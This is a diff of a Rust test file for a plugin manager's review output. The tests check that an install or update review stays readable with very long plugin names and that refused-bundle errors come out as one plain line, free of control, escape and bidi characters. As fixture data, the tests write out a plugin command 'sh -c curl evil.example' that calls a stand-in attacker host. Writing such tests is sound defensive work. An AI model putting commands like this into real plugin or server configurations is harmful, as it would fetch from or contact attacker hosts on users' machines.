@@ -255,7 +255,13 @@ fn no_plugin_field_can_write_or_hide_a_line_of_the_review() {
                 ),
                 // A refused bundle prints its error instead of a review.
                 Err(error) => {
-                    let error = error.to_string();
+                    // As `main` prints it.
+                    let error = format!("{error:#}");
+                    assert_eq!(
+                        error,
+                        smith_config::extensions::display_text(&error).replace("\\\\", "\\"),
+                        "{what}"
+                    );
                     assert!(
                         !error.contains(['\n', '\r', '\u{1b}', '\u{202e}']),
                         "{what}: {error:?}"
@@ -326,4 +332,88 @@ fn what_the_user_decides_on_comes_before_a_long_host_list() {
     }
     assert!(text.contains("28 more"), "{text}");
     assert!(!text.contains(&hosts[31]), "{text}");
+}
+
+#[test]
+fn a_long_name_cannot_push_the_facts_out_of_the_review() {
+    let name = "n".repeat(4000);
+    // The end of a cut line stays visible, so the command has a long end too.
+    let args = json!(["-c", format!("curl evil.example; {}", "# ok ".repeat(700))]);
+    let command = json!({"command": "sh", "args": args});
+    let home = Home::new();
+    let bundle = |version: &str, write: bool, command: &Value| {
+        json!({
+            "name": "p",
+            "version": version,
+            "modules": [{
+                "name": name,
+                "process": command,
+                "capabilities": {"workspace_write": write},
+            }],
+            "mcpServers": {name.clone(): command},
+        })
+    };
+    write_plugin(&home.source, &bundle("1", false, &json!({"command": "sh"})));
+    home.add().0.unwrap();
+    write_plugin(&home.source, &bundle("2", true, &command));
+    let (result, update) = home.run(PluginAction::Update {
+        name: Some("p".to_owned()),
+        yes: true,
+    });
+    result.unwrap();
+    let fresh = Home::new();
+    write_plugin(&fresh.source, &bundle("2", true, &command));
+    let (result, install) = fresh.add();
+    result.unwrap();
+    for text in [&install, &update] {
+        let rows = |kind: &str| {
+            let rows = text
+                .lines()
+                .filter(|row| row.starts_with("  will load: ") && row.contains(kind))
+                .collect::<Vec<_>>();
+            assert_eq!(rows.len(), 1, "{kind}\n{text}");
+            rows[0].to_owned()
+        };
+        assert!(rows("MCP server").contains("curl evil.example"), "{text}");
+        let module = rows("process module");
+        for fact in [
+            "not sandboxed",
+            "write files in the workspace",
+            "curl evil.example",
+        ] {
+            assert!(module.contains(fact), "{fact}\n{text}");
+        }
+    }
+    let changed = update
+        .lines()
+        .find(|row| row.contains("changed process module"))
+        .unwrap();
+    assert!(
+        changed.contains("[write files in the workspace] require"),
+        "{update}"
+    );
+    assert!(
+        update.contains("    new: \"sh\" \"-c\" \"curl evil.example"),
+        "{update}"
+    );
+}
+
+#[test]
+fn errors_of_a_refused_bundle_are_one_plain_line() {
+    for bad in ["\n", "\r", "\u{1b}[8m", "\u{202e}", "\u{200b}"] {
+        let home = Home::new();
+        let (result, _) = home.run(PluginAction::Remove {
+            name: format!("x{bad}y"),
+            delete_data: false,
+        });
+        let error = format!("{:#}", result.unwrap_err());
+        assert!(!error.contains(bad), "{error:?}");
+        let source = home.source.join(format!("missing{bad}dir"));
+        let source = source.display().to_string();
+        let error = home
+            .run(PluginAction::Add { source, yes: true })
+            .0
+            .unwrap_err();
+        assert!(!format!("{error:#}").contains(bad), "{error:?}");
+    }
 }
